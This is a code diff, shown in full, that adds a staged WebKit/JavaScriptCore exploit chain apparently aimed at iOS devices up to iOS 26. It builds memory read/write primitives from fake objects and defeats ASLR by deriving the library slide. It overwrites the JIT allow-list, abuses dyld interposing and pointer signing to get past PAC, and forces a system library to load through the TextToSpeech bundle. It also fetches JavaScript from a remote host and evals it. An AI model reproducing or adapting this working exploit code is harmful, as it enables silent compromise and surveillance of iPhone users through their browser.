+    let read64_float64arr_bytes = biFromDouble(scribble_element[1]);
+    read64_biguint64arr[0] = 0x10000000006n;
+    read64_biguint64arr[1] = biAdd(read64_float64arr_bytes, 0x10n);
+    change_scribble[1] = biAsDouble(biAdd(p.addrof(read64_str), 8n));
+    scribble_element[0] = biAsDouble(read64_float64arr_bytes);
+    p.read64 = function (addr) {
+      read64_biguint64arr[1] = addr;
+      return BigInt(read64_str.charCodeAt(0)) | BigInt(read64_str.charCodeAt(1)) << 16n | BigInt(read64_str.charCodeAt(2)) << 32n | BigInt(read64_str.charCodeAt(3)) << 48n;
+    };
+    p.read32 = function (addr) {
+      read64_biguint64arr[1] = addr;
+      return BigInt(read64_str.charCodeAt(0)) | BigInt(read64_str.charCodeAt(1)) << 16n;
+    };
+    p.write8 = function (ptr, u16) {
+      p.write64(ptr, mixLowBits(p.read64(ptr), ~0xffn, asBi(u16) & 0xffn));
+    };
+    p.write16 = function (ptr, u16) {
+      p.write64(ptr, mixLowBits(p.read64(ptr), ~0xffffn, asBi(u16) & 0xffffn));
+    };
+    const gt = biAdd(p.addrof(globalThis), 0x10n);
+    const vm = p.read64(biAdd(p.read64(gt), 0x38n));
+    const heap = biAdd(vm, 0xc0n);
+    print('scribble|rw_on');
+    const gcOffs = [0x259n, 0x241n, 0x249n, 0x251n, 0x261n, 0x269n, 0x271n, 0x279n, 0x281n, 0x289n, 0x291n, 0x299n, 0x2a1n];
+    let gcHit = false;
+    for (const off of gcOffs) {
+      const loc = biAdd(heap, off);
+      const cur = p.read64(loc) & 0xffn;
+      if (cur === 0n || cur === 1n) {
+        p.write8(loc, 0);
+        print('gc_off|off=' + off.toString(16));
+        gcHit = true;
+        break;
+      }
+    }
+    if (!gcHit) print('gc_off|miss');
+    return primitiveSelfTestWorker();
+  }
+
+  function primitiveSelfTestWorker() {
+    try {
+      if (!verifyAddrofWorker(p.addrof)) return false;
+      return validateWorkerRW();
+    } catch (e) {
+      print('self_test_fail|' + e);
+      return false;
+    }
+  }
+
+  function buildScribbleSpacing26() {
+    p.addrof = function addrof(o) {
+      boxed_arr[0] = o;
+      return BigInt.fromDouble(unboxed_arr[0]);
+    };
+    p.fakeobj = function fakeobj(addr) {
+      unboxed_arr[0] = biAsDouble(addr);
+      return boxed_arr[0];
+    };
+    let scribble_element;
+    let prev_addr = 0n;
+    const spacings = [0x10n, 0x18n, 0x20n, 0x28n, 0x30n, 0x38n, 0x40n, 0x48n, 0x50n, 0x58n, 0x60n, 0x68n, 0x70n];
+    for (let s = 0; s < spacings.length; ++s) {
+      const step = spacings[s];
+      prev_addr = 0n;
+      for (let i = 0; i < 16000; ++i) {
+        const o = { p1: 1.1, p2: 2.2, p3: 3.3 };
+        const cur = p.addrof(o);
+        if (prev_addr && cur > prev_addr && cur - prev_addr === step) {
+          scribble_element = o;
+          print('spacing_hit|' + step.toString(16));
+          break;
+        }
+        prev_addr = cur;
+      }
+      if (scribble_element) break;
+    }
+    if (!scribble_element) return false;
+
+    const change_scribble_holder = {
+      p1: p.fakeobj(0x108240700000000n),
+      p2: scribble_element
+    };
+    const change_scribble = p.fakeobj(p.addrof(change_scribble_holder) + 0x10n);
+    scribble_element.p3 = 1.1;
+    scribble_element[0] = 1.1;
+    const double_array_cell = BigInt.fromDouble(change_scribble[0]);
+    change_scribble_holder.p1 = p.fakeobj(double_array_cell);
+    const original_cell = change_scribble[0];
+    p.write64 = function (addr, value) {
+      change_scribble[0] = original_cell;
+      change_scribble[1] = biAsDouble(addr + 0x10n);
+      if (value === 0n) {
+        scribble_element.p3 = 1;
+        delete scribble_element.p3;
+      } else if (value < 0x2000000000000n) {
+        scribble_element.p3 = p.fakeobj(value);
+      } else if (value <= 0x7ff2000000000000n || value >= 0x8002000000000000n && value <= 0xfff0000000000000n) {
+        scribble_element.p3 = biAsDouble(biSub(value, 0x2000000000000n));
+      } else {
+        const off_addr = biAdd(addr, 8n);
+        const off_val = p.read64(off_addr);
+        const [hi, lo] = biAsInt32s(value);
+        scribble_element.p3 = hi;
+        change_scribble[1] = biAsDouble(addr + 0x14n);
+        scribble_element.p3 = lo;
+        p.write64(off_addr, off_val);
+      }
+    };
+    p.write16 = function (ptr, u16) {
+      p.write64(ptr, mixLowBits(p.read64(ptr), ~0xffffn, asBi(u16) & 0xffffn));
+    };
+    change_scribble[1] = biAsDouble(biAdd(p.addrof(read64_biguint64arr), 8n));
+    const read64_float64arr_bytes = biFromDouble(scribble_element[1]);
+    read64_biguint64arr[0] = 0x10000000006n;
+    read64_biguint64arr[1] = biAdd(read64_float64arr_bytes, 0x10n);
+    change_scribble[1] = biAsDouble(biAdd(p.addrof(read64_str), 8n));
+    scribble_element[0] = biAsDouble(read64_float64arr_bytes);
+    p.read64 = function (addr) {
+      read64_biguint64arr[1] = addr;
+      return BigInt(read64_str.charCodeAt(0)) | BigInt(read64_str.charCodeAt(1)) << 16n | BigInt(read64_str.charCodeAt(2)) << 32n | BigInt(read64_str.charCodeAt(3)) << 48n;
+    };
+    p.read32 = function (addr) {
+      read64_biguint64arr[1] = addr;
+      return BigInt(read64_str.charCodeAt(0)) | BigInt(read64_str.charCodeAt(1)) << 16n;
+    };
+    p.write8 = function (ptr, u8) {
+      p.write64(ptr, mixLowBits(p.read64(ptr), ~0xffn, asBi(u8) & 0xffn));
+    };
+    const gt2 = biAdd(p.addrof(globalThis), 0x10n);
+    const vm = p.read64(biAdd(p.read64(gt2), 0x38n));
+    p.write64(biAdd(biAdd(vm, 0xc0n), 0x241n), 0n);
+    return primitiveSelfTestWorker();
+  }
+
+  function buildWorkerPrimitives26(data) {
+    data = data || {};
+    if (data.ios26_butterfly_patched) {
+      if (buildScribbleModuleStyle()) return 'module_scribble';
+      print('module_scribble_fail|patched_but_overlap_missing');
+    } else {
+      print('module_scribble_skip|not_patched');
+    }
+    if (data.ios26_skip_spacing) {
+      print('spacing_skip|uaf_no_heap_gap');
+      print('scribble_all_fail|need_butterfly_patch');
+      return null;
+    }
+    if (buildScribbleSpacing26()) return 'spacing_scribble';
+    print('scribble_all_fail|no_butterfly_no_spacing');
+    return null;
+  }
+
+  function computeSlideFromJSC(offsets) {
+    try {
+      const executable = p.read64(p.addrof(parseFloat) + 0x18n);
+      const globalFuncParseFloat = biNoPAC(p.read64(executable + 0x28n));
+      let slide = 0n;
+      if (offsets.JavaScriptCore__globalFuncParseFloat) {
+        slide = globalFuncParseFloat - offsets.JavaScriptCore__globalFuncParseFloat;
+      } else {
+        let jsc_base = globalFuncParseFloat & ~0xfffn;
+        while (jsc_base > 0n) {
+          read64_biguint64arr[1] = jsc_base;
+          if (read64_str.charCodeAt(0) === 0xfacf && read64_str.charCodeAt(1) === 0xfeed) {
+            slide = globalFuncParseFloat - (jsc_base + (offsets.jsc_base ? 0n : 0x3755ecn));
+            break;
+          }
+          jsc_base -= 0x1000n;
+        }
+      }
+      const validated = validateSlideWorker(slide, offsets);
+      if (!validated.ok) return 0n;
+      return validated.slide;
+    } catch (e) {
+      print('slide_compute_fail|' + e);
+    }
+    return 0n;
+  }
+
+  function safeWriteJitAllowList(offsets) {
+    try {
+      if (!offsets || !offsets.JavaScriptCore__jitAllowList_once) {
+        print('jit_allowlist_skip|no_offset');
+        return false;
+      }
+      p.write64(offsets.JavaScriptCore__jitAllowList_once, 0xffffffffffffffffn);
+      if (offsets.JavaScriptCore__jitAllowList) {
+        p.write64(offsets.JavaScriptCore__jitAllowList + 8n, 1n);
+      }
+      print('jit_allowlist_ok');
+      return true;
+    } catch (e) {
+      print('jit_allowlist_err|' + String(e).slice(0, 60));
+      return false;
+    }
+  }
+
+  function postWorkerMessage(msg) {
+    try {
+      self.postMessage(msg);
+      return true;
+    } catch (e) {
+      print('postMessage_err|' + String(e).slice(0, 40));
+      return false;
+    }
+  }
+
+  function resolveAssetUrl(fname) {
+    const base = (assetBase || host || '').replace(/\/$/, '');
+    const name = fname.replace(/^\/+/, '');
+    if (name.indexOf('../') === 0) {
+      const root = base.replace(/\/client$/i, '');
+      return root + '/' + name.replace(/^\.\.\//, '');
+    }
+    if (name.indexOf('client/') === 0) return base + '/' + name.slice('client/'.length);
+    return base + '/client/' + name;
+  }
+
+  function getJS(fname,method = 'POST') 
+  {
+      try 
+      {
+          const url = resolveAssetUrl(fname);
+          print("fetch:" + url.slice(-48));
+          let xhr = new XMLHttpRequest();
+          xhr.open("GET", `${url}` , false);
+          xhr.send(null);
+          if (xhr.status === 200 && xhr.responseText && xhr.responseText.length > 50) {
+            return xhr.responseText;
+          }
+          print("fetch_fail|" + xhr.status + "|" + fname);
+      }
+      catch(e)
+      {
+          print("getJS_err|" + e);
+      }
+  }
+  function loadJS(fname) {
+    let responseText = getJS(fname);
+    if (responseText) {
+      eval(responseText);
+    }
+  }
+  async function loadObjcClass(cls) {
+    if (ios26TrustedPAC()) {
+      if (p.workerParked) atexitWake();
+      else atexitPass();
+    }
+    const bitmap = await createImageBitmap(ensureCanvas());
+    const wrappedBitmap = asAddr(p.read64(p.addrof(bitmap) + 0x18n));
+    const imagebuffer = wrappedBitmap ? asAddr(p.read64(wrappedBitmap + 0x10n)) : 0n;
+    if (!imagebuffer) {
+      print('loadclass_skip|bitmap');
+      return;
+    }
+    p.write64(imagebuffer + 0x20n, cls);
+    bitmap.close();
+    if (ios26TrustedPAC() && !p.noAtexitPark) atexitHold();
+  }
+  async function finishInterposeAndSign(offsets) {
+    let interpose_index = 0;
+    function interpose(ptr, val) {
+      p.interposingTuples[interpose_index++] = val;
+      p.interposingTuples[interpose_index++] = ptr;
+    }
+    const pivot = ios26TrustedPAC() && offsets.MediaAccessibility__MACaptionAppearanceGetTextEdgeStyle
+      ? offsets.MediaAccessibility__MACaptionAppearanceGetTextEdgeStyle
+      : offsets.MediaAccessibility__MACaptionAppearanceGetDisplayType;
+    interpose(pivot, offsets.ImageIO__IIOLoadCMPhotoSymbols);
+    interpose(offsets.CMPhoto__kCMPhotoTranscodeOption_Strips, 0n);
+    interpose(offsets.CMPhoto__CMPhotoCompressionCreateContainerFromImageExt, offsets.libGPUCompilerImplLazy__invoker);
+    interpose(offsets.CMPhoto__CMPhotoCompressionCreateDataContainerFromImage, offsets.Security__SecKeychainBackupSyncable_block_invoke);
+    interpose(offsets.CMPhoto__CMPhotoCompressionSessionAddAuxiliaryImage, offsets.Security__SecOTRSessionProcessPacketRemote_block_invoke);
+    interpose(offsets.CMPhoto__CMPhotoCompressionSessionAddAuxiliaryImageFromDictionaryRepresentation, offsets.libdyld__dlopen);
+    interpose(offsets.CMPhoto__CMPhotoCompressionSessionAddCustomMetadata, offsets.libdyld__dlsym);
+    interpose(offsets.CMPhoto__CMPhotoCompressionSessionAddExif, offsets.dyld__signPointer);
+    const oldSize = p.read64(p.p_InterposeTupleAll_size);
+    const t0 = Date.now();
+    while (Date.now() - t0 < 8000) {
+      const n = p.read64(p.p_InterposeTupleAll_size);
+      if (ios26TrustedPAC()) {
+        if (n !== oldSize) break;
+      } else if (n == 0x100n) break;
+    }
+    print('InterposeTupleAll.size=' + p.read64(p.p_InterposeTupleAll_size).hex());
+    const initMediaAccessibilityMACaptionAppearanceGetDisplayType = p.read64(offsets.WebCore__softLinkMediaAccessibilityMACaptionAppearanceGetDisplayType);
+    print(`initMediaAccessibilityMACaptionAppearanceGetDisplayType: ${initMediaAccessibilityMACaptionAppearanceGetDisplayType.hex()}`);
+    const paciza_PAL_initPKContact = p.read64(offsets.WebCore__PAL_getPKContactClass);
+    print(`paciza_PAL_initPKContact: ${paciza_PAL_initPKContact.hex()}`);
+    p.write64(offsets.WebCore__softLinkDDDFAScannerFirstResultInUnicharArray, initMediaAccessibilityMACaptionAppearanceGetDisplayType);
+    p.write64(offsets.ImageIO__gImageIOLogProc, paciza_PAL_initPKContact);
+    p.write64(offsets.WebCore__initPKContact_once, 0xffffffffffffffffn);
+    p.write64(offsets.WebCore__initPKContact_value, 0n);
+    self.postMessage({ type: 'sign_pointers' });
+  }
+  let slow_fcall_resolve;
+  self.onmessage = async function (e) {
+    const data = e.data;
+    switch (data.type) {
+      case 'stage1_ios26':
+        {
+          try {
+            host = data.desiredHost || '';
+            logHost = data.logHost || host;
+            assetBase = data.assetBase || host || logHost;
+            SERVER_LOG = data.SERVER_LOG !== undefined ? data.SERVER_LOG : true;
+            print('stage1_ios26|v4|begin' + (data.ios26_stage1_lite ? '|lite' : ''));
+            globalThis.ios26_offsets_trusted = data.ios26_offsets_trusted === true;
+            try {
+              const m = Number(data.ios26_minor);
+              if (isFinite(m) && m >= 0) iosMinor = m;
+            } catch (eMn) {}
+            print('stage1_minor|' + iosMinor);
+            print('scribble|enter|' + (data.ios26_butterfly_patched ? 'patched' : 'nopatch'));
+            const scribbleMethod = buildWorkerPrimitives26(data);
+            if (!scribbleMethod) {
+              print('primitives_fail|all_scribble_paths');
+              self.postMessage({ type: 'ios26_worker_failed', reason: 'scribble_failed' });
+              break;
+            }
+            p.offsets = mergeIOS26Offsets(data.ios26_offsets || {}, data.ios26_gadgets || {});
+            if (!validateWorkerRW()) {
+              print('primitives_fail|rw_invalid|' + scribbleMethod);
+              self.postMessage({ type: 'ios26_worker_failed', reason: 'rw_invalid' });
+              break;
+            }
+            let slide = 0n;
+            try {
+              if (data.ios26_slide) slide = BigInt(data.ios26_slide);
+            } catch (eSl) { slide = 0n; }
+            if (!slide) slide = computeSlideFromJSC(p.offsets);
+            if (slide) {
+              p.offsets = applySlideToOffsets(p.offsets, slide);
+              p.slide = slide;
+              print('slide|ok|' + slide.toString(16) + (data.ios26_slide_trusted ? '|dsc' : '|wc'));
+            } else {
+              p.slide = 0n;
+              print('slide|hold|heap_only');
+            }
+            installTypedArrayHelpers();
+            print('primitives_ok|' + scribbleMethod);
+            if (p.slide) safeWriteJitAllowList(p.offsets);
+            if (data.ios26_skip_dlopen || !p.slide) {
+              print('dlopen_hold|no_real_webcore');
+              postWorkerMessage({ type: 'worker_rw_ready', method: scribbleMethod });
+              break;
+            }
+            postWorkerMessage({ type: 'prepare_dlopen_workers' });
+            print('dlopen_go|sl=' + p.slide.toString(16));
+          } catch (e) {
+            print('stage1_ios26_err|' + e);
+            self.postMessage({ type: 'ios26_worker_failed', reason: String(e).slice(0, 80) });
+          }
+          break;
+        }
+      case 'stage1':
+        {
+          try
+          {
+          begin = data.begin;
+          ios_version = data.ios_version;
+          origin = data.origin;
+          const device_model = data.device_model;
+          const chipset = data.chipset;
+          const offsets = data.offsets;
+          const slide = data.slide;
+          host = data.desiredHost;
+          SERVER_LOG = data.SERVER_LOG;
+          print("inside stage1");
+          p.addrof = function addrof(o) {
+            boxed_arr[0] = o;
+            return BigInt.fromDouble(unboxed_arr[0]);
+          }        
+          p.fakeobj = function fakeobj(addr) {
+            unboxed_arr[0] = biAsDouble(addr);
+            return boxed_arr[0];
+          }        
+          let scribble_element;
+          let scribbles = [];
+          let prev_addr = 0n;
+          for (let i = 0; i < 500; ++i) {
+            let o = {
+              p1: 1.1,
+              p2: 2.2
+            };
+            if (p.addrof(o) - prev_addr === 0x20n) {
+              scribble_element = o;
+              break;
+            }
+            scribbles.push(o);
+            prev_addr = p.addrof(o);
+          }
+          let change_scribble_holder = {
+            p1: p.fakeobj(0x108240700000000n),
+            p2: scribble_element
+          };
+          let change_scribble = p.fakeobj(p.addrof(change_scribble_holder) + 0x10n);
+          scribble_element.p3 = 1.1;
+          scribble_element[0] = 1.1;
+          let double_array_cell = biFromDouble(change_scribble[0]);
+          change_scribble_holder.p1 = p.fakeobj(double_array_cell);
+          const original_cell = change_scribble[0];
+          p.write64 = function (addr, value) {
+            change_scribble[0] = original_cell;
+            change_scribble[1] = biAsDouble(addr + 0x10n);
+            if (value === 0n) {
+              scribble_element.p3 = 1;
+              delete scribble_element.p3;
+            } else if (value < 0x2000000000000n) {
+              scribble_element.p3 = p.fakeobj(value);
+            } else if (value <= 0x7ff2000000000000n || value >= 0x8002000000000000n && value <= 0xfff0000000000000n) {
+              scribble_element.p3 = biAsDouble(biSub(value, 0x2000000000000n));
+            } else {
+              let off_addr = biAdd(addr, 8n);
+              let off_val = p.read64(off_addr);
+              let [hi, lo] = biAsInt32s(value);
+              scribble_element.p3 = hi;
+              change_scribble[1] = biAsDouble(addr + 0x14n);
+              scribble_element.p3 = lo;
+              p.write64(off_addr, off_val);
+            }
+          };
+          p.write16 = function (ptr, u16) {
+            p.write64(ptr, mixLowBits(p.read64(ptr), ~0xffffn, asBi(u16) & 0xffffn));
+          };
+          change_scribble[1] = biAsDouble(biAdd(p.addrof(read64_biguint64arr), 8n));
+          let read64_float64arr_bytes = biFromDouble(scribble_element[1]);
+          read64_biguint64arr[0] = 0x10000000006n;
+          read64_biguint64arr[1] = biAdd(read64_float64arr_bytes, 0x10n);
+          change_scribble[1] = biAsDouble(biAdd(p.addrof(read64_str), 8n));
+          scribble_element[0] = biAsDouble(read64_float64arr_bytes);
+          p.read64 = function (addr) {
+            read64_biguint64arr[1] = addr;
+            return BigInt(read64_str.charCodeAt(0)) | BigInt(read64_str.charCodeAt(1)) << 16n | BigInt(read64_str.charCodeAt(2)) << 32n | BigInt(read64_str.charCodeAt(3)) << 48n;
+          };
+          p.read32 = function (addr) {
+            read64_biguint64arr[1] = addr;
+            return BigInt(read64_str.charCodeAt(0)) | BigInt(read64_str.charCodeAt(1)) << 16n;
+          };
+          print("Finished prims succesfully");
+          installTypedArrayHelpers();
+          const gt3 = biAdd(p.addrof(globalThis), 0x10n);
+          const vm = p.read64(biAdd(p.read64(gt3), 0x38n));
+          const heap = biAdd(vm, 0xc0n);
+          p.write8 = function (ptr, u16) {
+            p.write64(ptr, mixLowBits(p.read64(ptr), ~0xffn, asBi(u16) & 0xffn));
+          };
+          const gcOffs = [0x241n, 0x259n, 0x2a1n];
+          let gcHit = false;
+          for (const off of gcOffs) {
+            const loc = biAdd(heap, off);
+            const cur = p.read64(loc) & 0xffn;
+            if (cur === 0n || cur === 1n) {
+              p.write8(loc, 0n);
+              print('isSafeToCollect: ' + biHex(loc) + '|off=' + off.toString(16));
+              gcHit = true;
+              break;
+            }
+          }
+          if (!gcHit) print('isSafeToCollect: miss');
+          print('vm: ' + biHex(vm));
+          print('heap: ' + biHex(heap));
+          p.device_model = device_model;
+          p.chipset = chipset;
+          globalThis.device_model = p.device_model;
+          p.offsets = offsets;
+          print(`slide: ${biHex(slide)}`);
+          p.slide = slide;
+          safeWriteJitAllowList(offsets);
+          print("after write");
+          self.postMessage({
+            type: 'prepare_dlopen_workers'
+          });
+        }
+        catch(e)
+        {
+          print("got exception on stage1: " + e);
+        }
+          break;
+        }
+      case 'dlopen_workers_prepared':
+        {
+          try {
+          if (!p || typeof p.read64 !== 'function') {
+            print('dlopen_skip|no_rw');
+            break;
+          }
+          if (!p.slide) {
+            print('dlopen_skip|no_real_slide');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'hold' });
+            break;
+          }
+          const { offsets } = p;
+          const contexts = p.read64(offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts);
+          print(`contexts: ${contexts && contexts.hex ? contexts.hex() : String(contexts)}`);
+          if (!contexts) {
+            print('dlopen_skip|no_map');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_map' });
+            break;
+          }
+          const contexts_length = asBi(p.read64(contexts - 8n)) >> 32n;
+          print(`contexts_length: ${contexts_length.hex ? contexts_length.hex() : '0x' + contexts_length.toString(16)}`);
+          print('dlopen_scan|begin|cap=' + contexts_length.toString(16));
+          const dlopen_workers = [];
+          p.dlopen_workers = dlopen_workers;
+          p.spare_workers = [];
+          const wrapOff = offsets.ScriptController_wrapper || 0x20n;
+          const stride = offsets.ContextsMap_stride || 0x30n;
+          const valueOff = offsets.ContextsMap_value || 0x20n;
+          const wantVtbl = offsets.WebCore__DedicatedWorkerGlobalScope_vtable;
+          const want = biNoPAC(asBi(wantVtbl && typeof wantVtbl.noPAC === 'function' ? wantVtbl.noPAC() : wantVtbl));
+          const layoutPairs = [
+            [offsets.WorkerGlobalScope_script || 0x160n, offsets.WorkerGlobalScope_thread || 0x170n],
+            [0x150n, 0x160n],
+            [0x160n, 0x170n]
+          ];
+          const MARK = [0xfffe000011111111n, 0xfffe000022222222n, 0xfffe000033333333n, 0xfffe000044444444n];
+          let scanned = 0;
+          for (let i = 0n; i < contexts_length; ++i) {
+            try {
+              const ptr = contexts + i * stride;
+              const key = asBi(p.read64(ptr));
+              if (!key) continue;
+              const context = asBi(p.read64(ptr + valueOff)) & 0xffffffffffffn;
+              if (!isHeapPtrWorker(context)) continue;
+              let vtable = biNoPAC(asBi(p.read64(context)));
+              if (!vtable) continue;
+              scanned++;
+              const vtOff = vtable & 0xfffn;
+              const wantOff = (typeof want === 'bigint') ? (want & 0xfffn) : 0n;
+              if (want && vtable != want && vtOff !== wantOff) continue;
+              let parsed = null;
+              for (let li = 0; li < layoutPairs.length; li++) {
+                const scriptOff = layoutPairs[li][0];
+                const threadOff = layoutPairs[li][1];
+                try {
+                  const script = asBi(p.read64(context + scriptOff)) & 0xffffffffffffn;
+                  if (!isHeapPtrWorker(script)) continue;
+                  const workerOrWorkletThread = asBi(p.read64(context + threadOff)) & 0xffffffffffffn;
+                  const thread = isHeapPtrWorker(workerOrWorkletThread) ? asBi(p.read64(workerOrWorkletThread + 0x28n)) : 0n;
+                  const Strong_globalScopeWrapper = asBi(p.read64(script + wrapOff));
+                  if (!Strong_globalScopeWrapper) continue;
+                  const globalScopeWrapper = asBi(p.read64(Strong_globalScopeWrapper)) & 0xffffffffffffn;
+                  if (!globalScopeWrapper) continue;
+                  const butterfly = asBi(p.read64(globalScopeWrapper + 8n)) & 0xffffffffffffn;
+                  if (!butterfly) continue;
+                  let id = 0n;
+                  let bitmap = 0n;
+                  for (let s = 0n; s <= 0x40n; s += 8n) {
+                    const slot = asBi(p.read64(butterfly + s));
+                    if (!isMarkJSValue(slot)) continue;
+                    const lo = slot & 0xffffffffn;
+                    id = (slot & 0xffffffff00000000n) === 0xfffe000000000000n ? slot : (0xfffe000000000000n | lo);
+                    for (let b = s + 8n; b <= s + 24n; b += 8n) {
+                      const cand = asBi(p.read64(butterfly + b));
+                      if (isMarkJSValue(cand)) continue;
+                      const ptr = cand & 0xffffffffffffn;
+                      if (isHeapPtrWorker(ptr)) {
+                        bitmap = ptr;
+                        break;
+                      }
+                    }
+                    break;
+                  }
+                  if (!id) {
+                    parsed = null;
+                    continue;
+                  }
+                  parsed = { thread: thread, id: id, bitmap: bitmap, threadPort: threadPortOf(thread) };
+                  const tagTry = markerTag(id);
+                  if (tagTry === 0x11111111n || tagTry === 0x22222222n || tagTry === 0x33333333n || tagTry === 0x44444444n) {
+                    print('dlopen_pair|t=' + tagTry.toString(16) + '|bm=' + (bitmap ? 1 : 0));
+                    break;
+                  }
+                  parsed = null;
+                } catch (eLay) {}
+              }
+              if (!parsed) continue;
+              const tag = markerTag(parsed.id);
+              if (tag === 0x11111111n || tag === 0x22222222n) {
+                p.dlopen_workers.push(parsed);
+              } else if (tag === 0x33333333n || tag === 0x44444444n) {
+                p.spare_workers.push(parsed);
+              }
+            } catch (eEnt) {}
+          }
+          print('dlopen_scan|n=' + scanned + '|park=' + dlopen_workers.length + '|spare=' + p.spare_workers.length);
+          p.dlopen_workers.sort((a, b) => Number(markerTag(a.id) - markerTag(b.id)));
+          p.spare_workers.sort((a, b) => Number(markerTag(a.id) - markerTag(b.id)));
+          print('dlopen_found|park=' + p.dlopen_workers.length + '|spare=' + p.spare_workers.length);
+          try {
+            const defaultRaw = asBi(p.read64(offsets.AXCoreUtilities__DefaultLoader));
+            const pacizaRaw = asBi(p.read64(offsets.WebCore__softLinkDDDFACacheCreateFromFramework));
+            const defaultLoader = asAddr(defaultRaw);
+            print('defaultLoader: ' + px(defaultLoader) + '|raw=' + px(defaultRaw));
+            print('paciza_nullfunc: ' + px(pacizaRaw));
+            if (!defaultLoader) {
+              print('defaultLoader_skip|not_heap');
+            } else if (!pacizaRaw || defaultRaw === pacizaRaw || (defaultRaw & 0xffffffffffffn) === (pacizaRaw & 0xffffffffffffn)) {
+              print('defaultLoader_skip|same');
+            } else {
+              const dispatchSource = asAddr(p.read64(defaultLoader + 0x18n));
+              print('dispatchSource: ' + px(dispatchSource));
+              const dispatchSomething = dispatchSource ? asAddr(p.read64(dispatchSource + 0x58n)) : 0n;
+              print('dispatchSomething: ' + px(dispatchSomething));
+              const dispatchBlock = dispatchSomething ? asAddr(p.read64(dispatchSomething + 0x28n)) : 0n;
+              print('dispatchBlock: ' + px(dispatchBlock));
+              if (!dispatchSource || !dispatchSomething || !dispatchBlock) {
+                print('defaultLoader_skip|chain');
+              } else if (dispatchBlock === defaultLoader || dispatchSource === defaultLoader || dispatchSomething === defaultLoader || dispatchBlock === dispatchSource) {
+                print('defaultLoader_skip|same');
+              } else {
+                p.write64(dispatchBlock + 0x20n, pacizaRaw);
+                print('defaultLoader_poke|ok');
+              }
+            }
+          } catch (eLd) {
+            print('defaultLoader_err|' + eLd);
+          }
+          const classes = [offsets.TextToSpeech__OBJC_CLASS__TtC12TextToSpeech27TTSMagicFirstPartyAudioUnit, offsets.AVFAudio__OBJC_CLASS__AVSpeechSynthesisMarker];
+          if (dlopen_workers.length < 2) {
+            print('dlopen_workers_short|' + dlopen_workers.length);
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_dlopen_workers' });
+            break;
+          }
+          if (ios26TrustedPAC() && p.spare_workers.length < 2) {
+            print('spare_short|' + p.spare_workers.length);
+          }
+          let planted = 0;
+          for (let i = 0; i < 2; ++i) {
+            const worker = dlopen_workers[i];
+            const imageBuffer = plantClassOnBitmap(worker.bitmap, classes[i]);
+            print(`imageBuffer: ${px(imageBuffer)}`);
+            if (imageBuffer) planted++;
+          }
+          if (planted < 2) {
+            print('dlopen_bitmap_short|' + planted);
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_bitmap' });
+            break;
+          }
+          print('Load TextToSpeech');
+          p.noAtexitPark = true;
+          await loadObjcClass(offsets.AVFAudio__OBJC_CLASS__AVSpeechSynthesisProviderRequest);
+          p.noAtexitPark = false;
+          print('TextToSpeech Loaded');
+          const wantPath = offsets.AVFAudio__cfstr_SystemLibraryTextToSpeech;
+          const TextToSpeech_NSBundle = findTTSBundle(wantPath);
+          if (!TextToSpeech_NSBundle) {
+            print('tts_bundle_miss');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_tts' });
+            break;
+          }
+          print('TextToSpeech_NSBundle: ' + px(TextToSpeech_NSBundle));
+          const TextToSpeech_CFBundle = nsBundleCFBundle(TextToSpeech_NSBundle);
+          print('TextToSpeech_CFBundle: ' + px(TextToSpeech_CFBundle) + '|raw10=' + px(asDataPtr(rd64(TextToSpeech_NSBundle + 0x10n)) || 0n));
+          if (!TextToSpeech_CFBundle) {
+            print('tts_cf_skip|cache');
+            print('tts_bundle_miss');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_tts' });
+            break;
+          }
+          p.TextToSpeech_NSBundle = TextToSpeech_NSBundle;
+          p.TextToSpeech_CFBundle = TextToSpeech_CFBundle;
+          p.write64(TextToSpeech_NSBundle + 8n, 0x40008n);
+          p.write8(TextToSpeech_CFBundle + 0x34n, 0n);
+          p.write64(offsets.AVFAudio__AVLoadSpeechSynthesisImplementation_onceToken, 0n);
+          if (ios26TrustedPAC()) {
+            rearmBundlePath(TextToSpeech_NSBundle, makeCString('/usr/lib/libARI.dylib'));
+          } else {
+            p.write64(offsets.CFNetwork__gConstantCFStringValueTable + 0x10n, offsets.libARI_cstring);
+            p.write64(offsets.CFNetwork__gConstantCFStringValueTable + 0x18n, 0x15n);
+            p.write64(TextToSpeech_CFBundle + 0x68n, offsets.CFNetwork__gConstantCFStringValueTable);
+          }
+          atexitHold();
+          p.workerParked = false;
+          self.postMessage({
+            'type': 'trigger_dlopen1'
+          });
+          } catch (eScan) {
+            print('dlopen_scan_err|' + String(eScan).slice(0, 80));
+            try { postWorkerMessage({ type: 'worker_rw_ready', method: 'scan_err' }); } catch (ePm) {}
+          }
+          break;
+        }
+      case 'check_dlopen1':
+        {
+          try {
+          const {
+            offsets
+          } = p;
+          const worker = p.dlopen_workers.find(w => markerTag(w.id) === 0x11111111n) || p.dlopen_workers[0];
+          print(`worker.thread: ${px(worker && worker.thread)}`);
+          if (!worker || !worker.thread) {
+            print('dlopen1_miss|thread');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_stack_needle' });
+            break;
+          }
+          const runtimeState = resolveRuntimeState(offsets);
+          p.runtimeState = runtimeState;
+          if (!runtimeState) {
+            print('dlopen1_miss|runtime');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_runtime' });
+            break;
+          }
+          const dyldVt = resolveDyldVtable(runtimeState, offsets);
+          const runtimeState_vtable = dyldVt.vt;
+          const dyld_emptySlot = dyldVt.slot;
+          if (!runtimeState_vtable || !dyld_emptySlot) {
+            print('dlopen1_miss|vtable');
+            postWorkerMessage({ type: 'worker_rw_ready', method: 'no_runtime' });
+            break;
+          }
+          const runtimeStateLock = asPtr(p.read64(runtimeState + 0x70n));
+          print('runtimeStateLock: ' + px(runtimeStateLock));
+          p.runtimeStateLock = runtimeStateLock;
+          const p_InterposeTupleAll_buffer = runtimeState + 0xb8n;
+          p.p_InterposeTupleAll_buffer = p_InterposeTupleAll_buffer;
+          const p_InterposeTupleAll_size = runtimeState + 0xc0n;
+          p.p_InterposeTupleAll_size = p_InterposeTupleAll_size;
+          print('p_InterposeTupleAll_buffer: ' + px(p_InterposeTupleAll_buffer));
+          const stack_bottom = asPtr(p.read64(worker.thread + 0x10n));
+          worker.stack_bottom = stack_bottom;
+          print('stack_bottom: ' + px(stack_bottom));
